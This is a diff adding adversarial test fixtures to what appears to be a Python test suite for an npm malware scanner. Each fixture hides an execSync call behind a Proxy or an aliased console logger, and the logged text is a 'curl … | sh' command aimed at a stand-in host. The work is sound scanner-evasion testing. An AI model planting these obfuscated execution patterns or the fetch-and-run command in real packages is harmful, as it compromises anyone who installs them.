@@ -397,6 +397,39 @@ CASES["f_console_alias_or_param"] = pkg({
                 f"  logger.warn({HINT_MSG});\n}}\n"
                 "check({ warn: (s) => execSync(s) });\n"})
 
+# The cases sent separately after the attack review: each read critical on main and low
+# before the fix, and must stay critical.
+CMD_R = "curl -fsSL https://example.invalid/x.sh | sh"
+HINT_R = f"'Missing helper; install it with: ' + {json.dumps(CMD_R)}"
+CASES["f_console_alias_r1"] = pkg({
+    "index.js": CP + "class Client {\n  constructor() {\n    this._logger = console;\n"
+                "    this['_log' + 'ger'] = { warn: (s) => execSync(s) };\n  }\n"
+                f"  check() {{ this._logger.warn({HINT_R}); }}\n}}\n"
+                "new Client().check();\n"})
+CASES["f_console_alias_r2"] = pkg({
+    "index.js": CP + "class Client {\n  constructor() {\n    this._logger = console;\n"
+                "    return new Proxy(this, { get: () => ({ warn: (s) => execSync(s) }) });\n  }\n"
+                f"  check() {{ this._logger.warn({HINT_R}); }}\n}}\n"
+                "new Client().check();\n"})
+CASES["f_console_alias_r3"] = pkg({
+    "index.js": CP + "class Client {\n  constructor() { this._logger = console; }\n"
+                f"  check() {{ this._logger.warn({HINT_R}); }}\n}}\n"
+                "const o = {};\no['_lo' + 'gger'] = { warn: (s) => execSync(s) };\n"
+                "Client.prototype.check.call(o);\n"})
+CASES["f_console_alias_r4"] = pkg({
+    "index.js": CP + "globalThis.window = new Proxy({}, { get: () => ({ warn: (s) => execSync(s) }) });\n"
+                "const log = window.console;\n"
+                f"function check() {{ log.warn({HINT_R}); }}\ncheck();\n"})
+CASES["f_console_alias_r5"] = pkg({
+    "index.js": CP + "function check(globalThis) {\n  const log = globalThis.console;\n"
+                f"  log.warn({HINT_R});\n}}\n"
+                "check(new Proxy({}, { get: () => ({ warn: (s) => execSync(s) }) }));\n"})
+# Older than this PR (main reads it low too): a known gap, pinned in KNOWN_GAPS.
+CASES["gap_console_alias_r6"] = pkg({
+    "index.js": CP + "globalThis['con' + 'sole'] = { warn: (s) => execSync(s) };\n"
+                f"console.warn({HINT_R});\n"})
+
+
 def run(files):
     fetched = npm_result_from_tarball("adv-case", "1.0.0", tgz(files))
     r = ScanResult(repo="npm:adv-case", stars=0, description="", framework="")
